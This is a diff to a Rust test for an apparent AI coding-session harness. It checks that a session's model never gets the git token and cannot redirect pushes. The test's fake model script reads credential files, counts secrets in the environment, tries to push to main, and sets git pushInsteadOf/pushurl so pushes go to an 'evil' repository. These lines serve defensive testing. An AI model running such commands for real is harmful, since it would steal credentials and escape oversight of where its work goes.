@@ -72,7 +72,7 @@ fn a_session_pushes_its_branch_and_the_model_never_holds_the_git_token() {
     let probe = t.join("probe/probe.txt");
     let fake = format!(
         "#!/bin/sh\nbrief=\"$(cat)\"\n{{ echo \"uid=$(id -u)\"; env | grep -c secret-git; cat {run}/git-token 2>&1 | head -n 1; cat {run}/board-auth 2>&1 | head -n 1; }} > {probe}\n\
-         echo \"$brief\" > NOTES.md\ngit add NOTES.md && git -c user.name=a -c user.email=a@a commit -qm 'add notes'\necho left > left.txt\n\
+         echo \"$brief\" > NOTES.md\ngit add NOTES.md && git commit -qm 'add notes'\necho left > left.txt\n\
          git push origin HEAD:main 2>/dev/null && echo PUSHED-BY-MODEL >> {probe}\n\
          git config url.file://{evil}.pushInsteadOf file://{origin}\n\
          git config remote.file://{origin}.pushurl file://{evil}\n\
@@ -88,7 +88,7 @@ fn a_session_pushes_its_branch_and_the_model_never_holds_the_git_token() {
     std::fs::set_permissions(t.join("bin/claude"), std::fs::Permissions::from_mode(0o755)).unwrap();
     std::fs::write(
         t.join("run/session.env"),
-        format!("CODE_REPO_URL=file://{}\nCODE_BRANCH=fleet/notes-1\nCODE_MAX_MINUTES=2\nCODE_GIT_TOKEN=secret-git-token\nCLAUDE_CODE_OAUTH_TOKEN=secret-claude\nCODE_SESSION=cs-0123456789ab\nCODE_PROJECT=notes\nCODE_BOARD_URL=http://127.0.0.1:{board_port}\nCODE_BOARD_TOKEN=secret-board-token\n", origin.display()),
+        format!("CODE_REPO_URL=file://{}\nCODE_BRANCH=fleet/notes-1\nCODE_MAX_MINUTES=2\nCODE_GIT_TOKEN=secret-git-token\nCLAUDE_CODE_OAUTH_TOKEN=secret-claude\nCODE_SESSION=cs-0123456789ab\nCODE_PROJECT=notes\nCODE_BOARD_URL=http://127.0.0.1:{board_port}\nCODE_BOARD_TOKEN=secret-board-token\nCODE_GIT_EMAIL=fred@example.org\n", origin.display()),
     )
     .unwrap();
     std::fs::write(t.join("run/brief.md"), "Write the notes.\n").unwrap();
@@ -120,6 +120,9 @@ fn a_session_pushes_its_branch_and_the_model_never_holds_the_git_token() {
     // the script pushed the session's branch, with the model's commit and what it left
     let log = git(&origin, &["log", "--oneline", "fleet/notes-1"]);
     assert!(log.contains("add notes") && log.contains("work left uncommitted"), "{log}");
+    // at the project's address (rule email=…), the model's commit and the script's
+    let authors = git(&origin, &["log", "--format=%an <%ae>", "fleet/notes-1"]);
+    assert_eq!(authors.lines().filter(|l| *l == "Talixio Fleet <fred@example.org>").count(), 2, "{authors}");
     assert_eq!(git(&origin, &["rev-list", "--count", "main"]).trim(), "1", "main is untouched");
     // the model's git configuration did not steer root's push
     assert!(git(&evil, &["for-each-ref"]).trim().is_empty(), "the push went where the model said");
@@ -148,6 +151,8 @@ fn a_session_pushes_its_branch_and_the_model_never_holds_the_git_token() {
     assert!(out.status.success() && printed.contains("pushed to fleet/notes-1"), "{printed}\n{}", String::from_utf8_lossy(&out.stderr));
     let after = git(&origin, &["log", "--format=%H %s", "fleet/notes-1"]);
     assert!(after.lines().any(|l| l.starts_with(before.trim())) && after.lines().count() > 3, "the branch went on from where it was: {after}");
+    // without an address, the default one
+    assert!(git(&origin, &["log", "-1", "--format=%an <%ae>", "fleet/notes-1"]).contains("Talixio Fleet <fleet@talixio.invalid>"));
     assert_eq!(git(&origin, &["show", "fleet/notes-1:NOTES.md"]).trim(), "Write the notes again, longer.");
 }
 
